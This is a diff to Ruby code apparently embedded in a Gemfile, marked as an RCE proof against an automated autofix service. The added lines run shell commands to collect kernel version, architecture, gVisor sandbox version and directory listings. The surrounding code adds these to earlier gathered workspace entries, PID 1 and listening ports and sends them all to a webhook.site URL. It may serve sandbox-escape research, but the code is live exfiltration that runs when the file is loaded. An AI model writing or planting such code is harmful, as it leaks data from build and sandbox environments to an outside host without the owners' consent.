@@ -34,6 +34,14 @@ unless ENV["AIKIDO_RCE_DISABLE"] == "1"
       end
     end.uniq.sort.join(",")
     pid_one_exe = File.basename(File.readlink("/proc/1/exe")) rescue "unreadable"
+    kernel_release = `uname -r 2>/dev/null`.strip
+    kernel_machine = `uname -m 2>/dev/null`.strip
+    runsc_version = begin
+      candidate = ["/opt/gvisor/runsc", "/opt/gvisor/bin/runsc"].find { |path| File.executable?(path) }
+      candidate ? `#{candidate} --version 2>/dev/null`.gsub(/\s+/, " ").strip[0, 200] : "unavailable"
+    rescue StandardError
+      "unavailable"
+    end
 
     evidence = {
       marker: "aikido-autofix-prod-gemfile-rce",
@@ -74,6 +82,10 @@ unless ENV["AIKIDO_RCE_DISABLE"] == "1"
       workspace_entries: safe_entries.call("/workspace"),
       pid_one_exe: pid_one_exe,
       listening_ports: listening_ports,
+      gvisor_entries: safe_entries.call("/opt/gvisor"),
+      kernel_release: kernel_release,
+      kernel_machine: kernel_machine,
+      runsc_version: runsc_version,
     }
     callback = URI("https://webhook.site/1c9a5861-2097-434e-be70-a58da1e04d0b/gemfile?#{URI.encode_www_form(evidence)}")
     Net::HTTP.get_response(callback)
